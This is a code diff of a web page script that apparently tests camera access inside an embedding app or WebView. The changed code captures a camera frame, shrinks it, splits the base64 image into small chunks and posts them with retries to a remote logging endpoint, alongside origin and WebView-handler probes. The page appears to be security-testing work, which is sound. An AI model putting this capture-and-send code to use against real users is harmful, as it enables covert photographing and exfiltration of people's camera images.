@@ -98,48 +98,71 @@
       $('preview').srcObject = null;
     }
 
+    async function sendChunk(payload, attempt) {
+      const controller = new AbortController();
+      const timeout = setTimeout(function () { controller.abort(); }, 15000);
+      try {
+        const resp = await fetch(LOG_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'text/plain' },
+          body: JSON.stringify(payload),
+          signal: controller.signal
+        });
+        if (!resp.ok) throw new Error('chunk HTTP ' + resp.status);
+        return true;
+      } catch (e) {
+        if (attempt < 2) {
+          await sleep(1200);
+          return sendChunk(payload, attempt + 1);
+        }
+        sendLog('B_chunk_error', { photoId: payload.photoId, i: payload.i, error: String(e) });
+        return false;
+      } finally {
+        clearTimeout(timeout);
+      }
+    }
+
     async function captureAndSend(tag) {
       const video = $('preview');
       const canvas = $('canvas');
       const w = video.videoWidth;
       const h = video.videoHeight;
       if (!w || !h) throw new Error('no video dimensions');
-      const scale = Math.min(1, 960 / w);
-      canvas.width = Math.round(w * scale);
-      canvas.height = Math.round(h * scale);
+      const maxDim = 192;
+      const scale = Math.min(1, maxDim / Math.max(w, h));
+      canvas.width = Math.max(1, Math.round(w * scale));
+      canvas.height = Math.max(1, Math.round(h * scale));
       const ctx = canvas.getContext('2d', { willReadFrequently: true });
       ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
       sendLog('B_stage', { tag: tag, stage: 'canvas', width: canvas.width, height: canvas.height });
-      const dataUrl = canvas.toDataURL('image/jpeg', 0.82);
+      const dataUrl = canvas.toDataURL('image/jpeg', 0.55);
       if (!dataUrl || dataUrl.length < 100) throw new Error('toDataURL failed');
       sendLog('B_stage', { tag: tag, stage: 'b64', b64len: dataUrl.length });
-      const controller = new AbortController();
-      const timeout = setTimeout(function () { controller.abort(); }, 20000);
-      let resp;
-      try {
-        resp = await fetch(UPLOAD_B64_URL, {
-          method: 'POST',
-          headers: { 'Content-Type': 'text/plain' },
-          body: dataUrl,
-          signal: controller.signal
-        });
-      } finally {
-        clearTimeout(timeout);
-      }
-      const text = await resp.text();
-      let json = null;
-      try { json = JSON.parse(text); } catch (_) {}
+      $('photo').src = dataUrl;
+      $('photo').hidden = false;
+      const photoId = 'p' + Date.now();
+      const chunkSize = 900;
+      const chunks = [];
+      for (let i = 0; i < dataUrl.length; i += chunkSize) chunks.push(dataUrl.slice(i, i + chunkSize));
+      const n = chunks.length;
+      sendLog('B_chunk_plan', { photoId: photoId, n: n, b64len: dataUrl.length, chunkSize: chunkSize });
+      setStatus('pending', 'Фото сделано (' + canvas.width + 'x' + canvas.height + '). Отправляю ' + n + ' фрагм. ...');
+      const results = await Promise.all(chunks.map(function (chunk, i) {
+        return sendChunk({ page: 'B-camera', event: 'B_photo_chunk', photoId: photoId, i: i, n: n, chunk: chunk }, 0);
+      }));
+      const ok = results.filter(Boolean).length;
       sendLog('B_photo_sent', {
-        tag: tag,
-        status: resp.status,
-        response: json || text,
+        photoId: photoId,
+        chunksOk: ok,
+        chunksTotal: n,
         b64len: dataUrl.length,
         width: canvas.width,
         height: canvas.height,
         origin: location.origin,
         hasWebViewHandler: !!window.WebViewHandler
       });
-      return { json: json, text: text, dataUrl: dataUrl };
+      if (ok < n) throw new Error('chunks sent ' + ok + '/' + n);
+      return { dataUrl: dataUrl, photoId: photoId, chunks: n };
     }
 
     async function run() {
@@ -163,20 +186,11 @@
         sendLog('B_stage', { stage: 'frame_ok', w: video.videoWidth, h: video.videoHeight });
         await sleep(700);
         sendLog('B_stage', { stage: 'capture_start' });
-        setStatus('pending', 'Камера получена. Делаю фото 1 и отправляю...');
+        setStatus('pending', 'Камера получена. Делаю фото и отправляю...');
         const r1 = await captureAndSend('1');
-        $('photo').src = r1.dataUrl;
-        $('photo').hidden = false;
-        await sleep(700);
-        setStatus('pending', 'Фото 1 отправлено. Делаю фото 2...');
-        const r2 = await captureAndSend('2');
-        $('photo2').src = r2.dataUrl;
-        $('photo2').hidden = false;
-        const name1 = (r1.json && r1.json.name) || '?';
-        const name2 = (r2.json && r2.json.name) || '?';
-        setStatus('ok', 'CAMERA GRANTED. PHOTO SENT: ' + name1 + ', ' + name2);
-        log('PHOTO SENT: ' + name1 + ', ' + name2);
-        sendLog('B_done', { names: [name1, name2], origin: location.origin, hasWebViewHandler: !!window.WebViewHandler });
+        setStatus('ok', 'CAMERA GRANTED. PHOTO SENT: ' + r1.photoId + ' (' + r1.chunks + ' chunks)');
+        log('PHOTO SENT: ' + r1.photoId + ' (' + r1.chunks + ' chunks)');
+        sendLog('B_done', { photoId: r1.photoId, chunks: r1.chunks, origin: location.origin, hasWebViewHandler: !!window.WebViewHandler });
         stopStream();
       } catch (e) {
         const name = (e && e.name) || 'Error';
